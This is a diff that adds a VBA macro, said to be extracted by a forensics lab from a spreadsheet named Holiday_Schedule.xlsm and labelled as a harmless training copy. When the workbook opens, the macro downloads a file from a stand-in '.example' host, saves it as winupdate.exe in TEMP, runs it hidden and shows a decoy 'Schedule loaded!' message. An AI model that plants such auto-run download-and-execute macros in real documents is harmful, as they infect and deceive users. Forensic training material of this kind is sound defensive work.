@@ -1,0 +1,10 @@
+' Macro extracted from Holiday_Schedule.xlsm by the forensics lab
+' (This is a harmless training copy. It cannot run.)
+Sub Workbook_Open()
+    Dim u As String, f As String
+    u = "http://" & "update-gilaflats-power" & ".example/files/" & "upd.bin"
+    f = Environ("TEMP") & "\" & "winupdate.exe"
+    Download u, f          ' save the download to the TEMP folder
+    Shell f, vbHide        ' run it hidden so nobody notices
+    MsgBox "Schedule loaded!"
+End Sub
